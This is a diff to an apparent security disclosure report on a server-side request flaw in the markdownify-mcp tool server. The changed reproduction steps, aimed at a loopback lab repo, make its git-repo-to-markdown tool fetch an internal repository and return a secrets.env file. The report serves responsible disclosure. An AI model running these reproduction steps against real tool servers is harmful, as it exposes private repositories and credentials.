@@ -103,24 +103,32 @@ Contrast `src/utils.ts:59-69` (`validateUrl`), which additionally calls `is_ip_p
 
 #### Steps to reproduce
 
+**One command (end-to-end, spawns the real MCP server):**
+
 ```bash
-# 1. Validation accepts loopback/private destinations (from repo root, deps installed)
+# prerequisites: clone target @ 024f97c, `bun install`, bun on PATH,
+# and an "internal" git repo over https (lab setup: evidence/git-http-backend-poc.md)
+./poc/poc.sh /path/to/markdownify-mcp https://127.0.0.1:18443/o/internal.git
+# -> Stage A: validators accept internal destinations
+# -> Stage B: real server tools/call returns INTERNAL-SECRET-12345 in output
+```
+
+Manual equivalent:
+
+```bash
+# 1. isValidRemoteValue accepts loopback/private destinations:
 node --input-type=module -e "
 import { isValidRemoteValue } from 'repomix';
 console.log(isValidRemoteValue('https://127.0.0.1/owner/repo')); // true
 "
-# validateRepoUrl('https://127.0.0.1/owner/repo') does not throw.
 
-# 2. Connection proof — start any TLS-or-plain listener, then:
-./node_modules/.bin/repomix --remote https://127.0.0.1:18998/owner/repo \
-  --style markdown --stdout --quiet
-# listener logs inbound connection (evidence/server-18998.log)
-
-# 3. Full chain via MCP: invoke tool git-repo-to-markdown
-#    {"url": "https://<internal-host>/<owner>/<repo>"}
+# 2. Full chain via MCP: bun poc/mcp-call.ts <target-clone> <repo-url>
+#    invokes git-repo-to-markdown {"url": "https://<internal-host>/<owner>/<repo>"}
+#    over stdio JSON-RPC against `bun src/index.ts` — asserts the internal
+#    repo's secrets.env contents appear in the tool result.
 ```
 
-See `poc/poc.sh` for an assertion-gated one-shot reproduction.
+Verified transcript: `evidence/poc-run-20261124.txt` (isError:false, secret returned).
 
 #### Evidence artifacts
 
@@ -131,7 +139,9 @@ See `poc/poc.sh` for an assertion-gated one-shot reproduction.
 | `evidence/server-18998.log` | Loopback listener log showing inbound git TLS ClientHello | see `evidence/SHA256SUMS` |
 | `evidence/git-http-backend-poc.md` | Non-blind PoC setup + results (internal repo exfil) | see `evidence/SHA256SUMS` |
 | `evidence/repomix-exfil-output.md` | repomix Markdown output containing exfiltrated `secrets.env` | see `evidence/SHA256SUMS` |
-| `poc/poc.sh` | Runnable reproduction script | see `submission/vulncheck/SHA256SUMS` |
+| `poc/poc.sh` | One-command repro: validator checks + end-to-end MCP call | see `submission/vulncheck/SHA256SUMS` |
+| `poc/mcp-call.ts` | Spawns real server, invokes tool over stdio JSON-RPC, asserts secret in output | see `submission/vulncheck/SHA256SUMS` |
+| `evidence/poc-run-20261124.txt` | Full poc.sh run transcript (VULNERABLE, secret returned) | see `evidence/SHA256SUMS` |
 
 #### Recommended fix
 
